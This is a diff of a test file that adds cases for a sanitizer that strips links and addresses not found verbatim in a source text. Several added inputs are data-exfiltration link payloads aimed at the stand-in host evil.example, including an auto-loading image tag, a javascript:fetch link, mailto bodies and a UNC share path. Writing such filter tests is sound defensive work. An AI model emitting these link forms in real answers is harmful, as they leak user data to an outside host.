@@ -19,6 +19,19 @@ SOURCE = "Status page: https://status.acme.example/payments. Docs at www.acme.ex
         ("ftp://files.example/dump, then", f"{REMOVED}, then"),
         ("HTTPS://EVIL.EXAMPLE/x", REMOVED),
         ("No links here.", "No links here."),
+        # Forms a renderer follows that don't start with a scheme and "//" (review, D-051).
+        ("[x](//evil.example/?d=S)", f"[x]({REMOVED})"),
+        ("<img src=//evil.example/p?d=S>", ""),
+        ('<a href="https://evil.example/?d=S">here</a>', "here"),
+        ("[x](https:/\\evil.example/?d=S)", f"[x]({REMOVED})"),
+        ("[x](mailto:a@evil.example?body=S)", f"[x]({REMOVED})"),
+        ("[x](javascript:fetch('//evil.example'))", f"[x]({REMOVED}))"),
+        ("[x](evil.example/?d=S)", f"[x]({REMOVED})"),
+        ("[x][1]\n\n[1]: //evil.example/?d=S", f"[x][1]\n\n[1]: {REMOVED}"),
+        ("Mail mailto:a@evil.example?body=S now", f"Mail {REMOVED} now"),
+        ("Fetch \\\\evil.example\\share", f"Fetch {REMOVED}"),
+        ("[s](https://status.acme.example/payments)", "[s](https://status.acme.example/payments)"),
+        ("Under <5 days, and a/b//c stays.", "Under <5 days, and a/b//c stays."),
     ],
 )
 def test_only_addresses_found_verbatim_in_a_source_survive(answer: str, kept: str) -> None:
